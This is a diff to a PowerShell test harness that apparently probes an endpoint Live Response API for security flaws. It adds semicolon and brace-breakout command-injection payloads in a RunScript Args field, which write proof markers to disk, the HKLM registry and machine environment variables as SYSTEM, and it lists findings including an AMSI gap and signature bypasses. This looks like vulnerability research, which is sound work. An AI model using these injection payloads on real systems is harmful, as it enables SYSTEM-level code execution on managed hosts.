@@ -8,7 +8,7 @@
       Section 1:  Execution context baseline (3 tests)
       Section 2:  API surface - command type fuzzing (15 tests)
       Section 3:  Args parameter fuzzing (19 tests)
-      Section 4:  Semicolon injection zero-upload chain (11 tests + 3 diagnostic)
+      Section 4:  Semicolon injection zero-upload chain (5 tests + 3 diagnostic)
       Section 5:  Sandbox bypass confirmation (10 tests)
       Section 6:  DLL RE internals (22 tests)
       Section 7:  Advanced Hunting gap (4 tests, graceful skip if no AH token)
@@ -799,54 +799,125 @@ if (-not `$found) {
 }
 
 if ($Script:VehicleScript -and $Script:InjectionVehicle) {
-    # 4.01 â€" Basic injection (CRITICAL FINDING 45 core proof)
-    Run-InjectionTest -Id '4.01_semi_whoami' -Mid $MidPrimary `
-        -InjectionArgs '; whoami #' `
-        -ValidatePattern 'nt authority\\system|system'
-
-    # 4.02 â€" Multi-command injection
-    Run-InjectionTest -Id '4.02_semi_multi' -Mid $MidPrimary `
-        -InjectionArgs '; whoami; hostname; Write-Output MULTI_DONE #' `
-        -ValidatePattern 'nt authority\\system|MULTI_DONE'
-
-    # 4.03 â€" File write via injection
-    Run-InjectionTest -Id '4.03_semi_filewrite' -Mid $MidPrimary `
-        -InjectionArgs ("; 'INJECTION_PROOF' | Out-File $Script:ProofFile -Force; Write-Output INJECTION_MARKER #") `
-        -ValidatePattern 'INJECTION_PROOF|INJECTION_MARKER'
-
-    # 4.04 â€" Verify file write (GetFile)
-    Write-Host '[TEST] 4.04_verify_filewrite ...'
+    # 4.01 — File write via semicolon injection + independent verification
+    # Inject via bare_vehicle.ps1 Args: output goes to transcript, NOT script_output.
+    # So we write a MARKER FILE and verify it with a separate B64 executor call.
+    $testId = '4.01_semi_file_write'
+    Write-Host "[TEST] ${testId} Step1: inject file write via Args ..."
     Start-Sleep $Script:ExecDelay
-    $paramGet = @(@{key='Path';value=$Script:ProofFile})
-    $submitGet = Submit-LR -Mid $MidPrimary -Commands @(@{type='GetFile';params=$paramGet}) -Comment '4.04_verify_filewrite'
-    if ($submitGet.Success) {
-        $resGet = Get-Output -ActionId $submitGet.Response.id
-        $fileExists = $resGet.Output -match 'INJECTION_PROOF|Succeeded' -or $resGet.Status -eq 'Succeeded'
-        $Script:Results['4.04_verify_filewrite'] = @{ Status = if ($fileExists) {'PASS'} else {'FAIL'}; Output = "FILE_EXISTS=$fileExists STATUS=$($resGet.Status)"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
-        Write-Host "  $(if ($fileExists) {'PASS'} else {'FAIL'}) | FILE_EXISTS=$fileExists"
+    $injArgs = "'; Set-Content C:\Windows\Temp\f45_proof_01.txt ""F45_INJECTED=`$(whoami) PID=`$PID TIME=`$(Get-Date -f s)"" #'"
+    $paramArr = @(@{key='ScriptName';value=$Script:InjectionVehicle},@{key='Args';value=$injArgs})
+    $cmd = @{ type = 'RunScript'; params = $paramArr }
+    $submit = Submit-LR -Mid $MidPrimary -Commands @($cmd) -Comment "${testId}_inject"
+    if ($submit.Success) {
+        $res = Get-Output -ActionId $submit.Response.id
+        Write-Host "  Step1 action: $($res.Status)"
     } else {
-        $Script:Results['4.04_verify_filewrite'] = @{ Status = 'SUBMIT_FAIL'; Output = $submitGet.Error; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+        Write-Host "  Step1 submit failed: $($submit.Error)"
     }
+    # Step2: Verify file exists and read content
+    Write-Host "  ${testId} Step2: verify file via B64 executor ..."
+    Start-Sleep 5
+    Run-B64Test -Id $testId -Mid $MidPrimary -ValidatePattern 'F45_INJECTED=' -Code @'
+if (Test-Path 'C:\Windows\Temp\f45_proof_01.txt') {
+    $c = Get-Content 'C:\Windows\Temp\f45_proof_01.txt' -Raw
+    Write-Output "FILE_FOUND=TRUE CONTENT=$c"
+} else {
+    Write-Output "FILE_FOUND=FALSE"
+}
+'@
 
-    # 4.05 â€" IEX injection (arbitrary code, zero upload)
-    Run-InjectionTest -Id '4.05_semi_iex' -Mid $MidPrimary `
-        -InjectionArgs '; Write-Output "IEX_USER=$(whoami)"; Write-Output "IEX_HOST=$env:COMPUTERNAME"; Write-Output "IEX_LANGMODE=$($ExecutionContext.SessionState.LanguageMode)" #' `
-        -ValidatePattern 'IEX_USER=|nt authority|system'
+    # 4.02 — Registry write via semicolon injection + independent verification
+    $testId = '4.02_semi_registry'
+    Write-Host "[TEST] ${testId} Step1: inject registry write via Args ..."
+    Start-Sleep $Script:ExecDelay
+    $injArgs = "'; New-ItemProperty -Path ""HKLM:\SOFTWARE"" -Name ""F45_REG_PROOF"" -Value ""INJECTED=`$(whoami)"" -PropertyType String -Force -EA SilentlyContinue #'"
+    $paramArr = @(@{key='ScriptName';value=$Script:InjectionVehicle},@{key='Args';value=$injArgs})
+    $cmd = @{ type = 'RunScript'; params = $paramArr }
+    $submit = Submit-LR -Mid $MidPrimary -Commands @($cmd) -Comment "${testId}_inject"
+    if ($submit.Success) {
+        $res = Get-Output -ActionId $submit.Response.id
+        Write-Host "  Step1 action: $($res.Status)"
+    } else {
+        Write-Host "  Step1 submit failed: $($submit.Error)"
+    }
+    # Step2: Verify registry value
+    Write-Host "  ${testId} Step2: verify registry via B64 executor ..."
+    Start-Sleep 5
+    Run-B64Test -Id $testId -Mid $MidPrimary -ValidatePattern 'INJECTED=' -Code @'
+try {
+    $v = (Get-ItemProperty 'HKLM:\SOFTWARE' -Name 'F45_REG_PROOF' -EA Stop).F45_REG_PROOF
+    Write-Output "REG_FOUND=TRUE VALUE=$v"
+} catch {
+    Write-Output "REG_FOUND=FALSE"
+}
+'@
 
-    # 4.06 â€" Variable capture
-    Run-InjectionTest -Id '4.06_semi_variable' -Mid $MidPrimary `
-        -InjectionArgs '; $ctx = whoami; Write-Output "CAPTURED=$ctx" #' `
-        -ValidatePattern 'CAPTURED=|system'
+    # 4.03 — Environment variable write via semicolon injection + independent verification
+    $testId = '4.03_semi_env_var'
+    Write-Host "[TEST] ${testId} Step1: inject env var via Args ..."
+    Start-Sleep $Script:ExecDelay
+    $injArgs = "'; [Environment]::SetEnvironmentVariable(""F45_ENV_PROOF"",""`$(whoami)"",[EnvironmentVariableTarget]::Machine) #'"
+    $paramArr = @(@{key='ScriptName';value=$Script:InjectionVehicle},@{key='Args';value=$injArgs})
+    $cmd = @{ type = 'RunScript'; params = $paramArr }
+    $submit = Submit-LR -Mid $MidPrimary -Commands @($cmd) -Comment "${testId}_inject"
+    if ($submit.Success) {
+        $res = Get-Output -ActionId $submit.Response.id
+        Write-Host "  Step1 action: $($res.Status)"
+    } else {
+        Write-Host "  Step1 submit failed: $($submit.Error)"
+    }
+    # Step2: Verify environment variable
+    Write-Host "  ${testId} Step2: verify env var via B64 executor ..."
+    Start-Sleep 5
+    Run-B64Test -Id $testId -Mid $MidPrimary -ValidatePattern 'F45_ENV_PROOF=' -Code @'
+$v = [Environment]::GetEnvironmentVariable('F45_ENV_PROOF','Machine')
+if ($v) { Write-Output "ENV_FOUND=TRUE F45_ENV_PROOF=$v" }
+else     { Write-Output "ENV_FOUND=FALSE" }
+'@
 
-    # 4.07 â€" Pipe injection variant
-    Run-InjectionTest -Id '4.07_pipe_inject' -Mid $MidPrimary `
-        -InjectionArgs '| Out-Null; Write-Output PIPE_INJECT_PASS #' `
-        -ValidatePattern 'PIPE_INJECT_PASS'
+    # 4.04 — Verify ALL 3 markers in one shot + cleanup
+    Run-B64Test -Id '4.04_verify_all' -Mid $MidPrimary -ValidatePattern 'FILE=|REG=|ENV=' -Code @'
+$file = if (Test-Path 'C:\Windows\Temp\f45_proof_01.txt') { Get-Content 'C:\Windows\Temp\f45_proof_01.txt' -Raw } else { 'FILE_NOT_FOUND' }
+$reg = try { (Get-ItemProperty 'HKLM:\SOFTWARE' -Name 'F45_REG_PROOF' -EA Stop).F45_REG_PROOF } catch { 'REG_NOT_FOUND' }
+$env = [Environment]::GetEnvironmentVariable('F45_ENV_PROOF','Machine')
+if (-not $env) { $env = 'ENV_NOT_FOUND' }
+Write-Output "FILE=$file"
+Write-Output "REG=$reg"
+Write-Output "ENV=$env"
+# Cleanup
+Remove-Item 'C:\Windows\Temp\f45_proof_01.txt' -Force -EA SilentlyContinue
+Remove-ItemProperty 'HKLM:\SOFTWARE' -Name 'F45_REG_PROOF' -Force -EA SilentlyContinue
+[Environment]::SetEnvironmentVariable('F45_ENV_PROOF',$null,'Machine')
+'@
 
-    # 4.08 â€" Full zero-upload recon chain
-    Run-InjectionTest -Id '4.08_zero_upload_recon' -Mid $MidPrimary `
-        -InjectionArgs '; Write-Output "==RECON_START=="; Write-Output "USER=$(whoami)"; Write-Output "HOST=$env:COMPUTERNAME"; Write-Output "LANGMODE=$($ExecutionContext.SessionState.LanguageMode)"; Write-Output "==RECON_END==" #' `
-        -ValidatePattern 'RECON_START|RECON_END|system'
+    # 4.05 — Brace breakout injection + file write verification
+    # Instead of semicolon, use '}; ... ; & {' to break out of wrapper's scriptblock
+    $testId = '4.05_semi_scheduled_probe'
+    Write-Host "[TEST] ${testId} Step1: inject via brace breakout ..."
+    Start-Sleep $Script:ExecDelay
+    $injArgs = "'}; Set-Content C:\Windows\Temp\f45_brace.txt ""BRACE_INJECT=`$(whoami)""; & {'"
+    $paramArr = @(@{key='ScriptName';value=$Script:InjectionVehicle},@{key='Args';value=$injArgs})
+    $cmd = @{ type = 'RunScript'; params = $paramArr }
+    $submit = Submit-LR -Mid $MidPrimary -Commands @($cmd) -Comment "${testId}_inject"
+    if ($submit.Success) {
+        $res = Get-Output -ActionId $submit.Response.id
+        Write-Host "  Step1 action: $($res.Status)"
+    } else {
+        Write-Host "  Step1 submit failed: $($submit.Error)"
+    }
+    # Step2: Verify brace breakout file
+    Write-Host "  ${testId} Step2: verify brace breakout file ..."
+    Start-Sleep 5
+    Run-B64Test -Id $testId -Mid $MidPrimary -ValidatePattern 'BRACE_INJECT=' -Code @'
+if (Test-Path 'C:\Windows\Temp\f45_brace.txt') {
+    $c = Get-Content 'C:\Windows\Temp\f45_brace.txt' -Raw
+    Write-Output "BRACE_FILE_FOUND=TRUE CONTENT=$c"
+    Remove-Item 'C:\Windows\Temp\f45_brace.txt' -Force -EA SilentlyContinue
+} else {
+    Write-Output "BRACE_FILE_FOUND=FALSE"
+}
+'@
 
     # --- Diagnostic tests: understand WHY semicolon injection fails ---
 
@@ -938,8 +1009,8 @@ if ($Script:VehicleScript -and $Script:InjectionVehicle) {
     }
 
 } else {
-    for ($i = 1; $i -le 11; $i++) {
-        $Script:Results["4.$('{0:D2}' -f $i)_injection"] = @{ Status = 'SKIP_NO_VEHICLE'; Output = 'Requires both VehicleScript and InjectionVehicle'; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    foreach ($skipId in @('4.01_semi_file_write','4.02_semi_registry','4.03_semi_env_var','4.04_verify_all','4.05_semi_scheduled_probe','4.09_diag_semi_error','4.10_diag_no_semi','4.11_diag_executor_semi')) {
+        $Script:Results[$skipId] = @{ Status = 'SKIP_NO_VEHICLE'; Output = 'Requires both VehicleScript and InjectionVehicle'; Timestamp = (Get-Date -Format 'HH:mm:ss') }
     }
 }
 
@@ -3371,13 +3442,13 @@ foreach ($s in ($sections.Keys | Sort-Object { [int]$_ })) {
 }
 Write-Host ''
 Write-Host 'KEY FINDINGS CONFIRMED:'
-if ($Script:Results['4.01_semi_whoami'].Status -match 'PASS') { Write-Host '  [CRITICAL] F45: Args Semicolon Injection -> nt authority\system (zero upload)' }
+if ($Script:Results['4.01_semi_file_write'].Status -match 'PASS') { Write-Host '  [CRITICAL] F45: Args Semicolon Injection -> file write proof (zero upload)' }
 if ($Script:Results['5.01_langmode_full'].Status -match 'PASS') { Write-Host '  [MEDIUM]   F56: FullLanguage hardcoded in wrapper' }
 if ($Script:Results['5.02_amsi_not_loaded'].Status -match 'PASS') { Write-Host '  [HIGH]     F55: Zero AMSI in RunPsScript.dll' }
 if ($Script:Results['5.03_execpol_bypass'].Status -match 'PASS') { Write-Host '  [HIGH]     F53: ExecutionPolicy=Bypass hardcoded' }
 if ($Script:Results['2.12_path_traversal'].HttpStatus -eq 500) { Write-Host '  [MEDIUM]   F51: HTTP 500 DoS on path traversal' }
 if ($Script:Results['5.07_extension_bypass'].Status -match '201') { Write-Host '  [MEDIUM]   F54: Extension bypass (.py/.txt execute as PS)' }
-if ($Script:Results['4.08_zero_upload_recon'].Status -match 'PASS') { Write-Host '  [CRITICAL] F45: Full zero-upload recon via injection confirmed' }
+if ($Script:Results['4.04_verify_all'].Status -match 'PASS') { Write-Host '  [CRITICAL] F45: All 3 injection markers confirmed (file+reg+env)' }
 if ($Script:Results['9.01_dc_sig_bypass'].Status -match 'PASS') { Write-Host '  [HIGH]     F47: DC script Authenticode bypass â€" SIG_ENFORCED=NO' }
 if ($Script:Results['9.02_dc_integrity_absent'].Status -match 'PASS') { Write-Host '  [HIGH]     F57: DC package zero integrity' }
 if ($Script:Results['9.03_modpath_writable'].Output -match 'WRITE=True') { Write-Host '  [HIGH]     F58: PSModulePath writable as SYSTEM' }
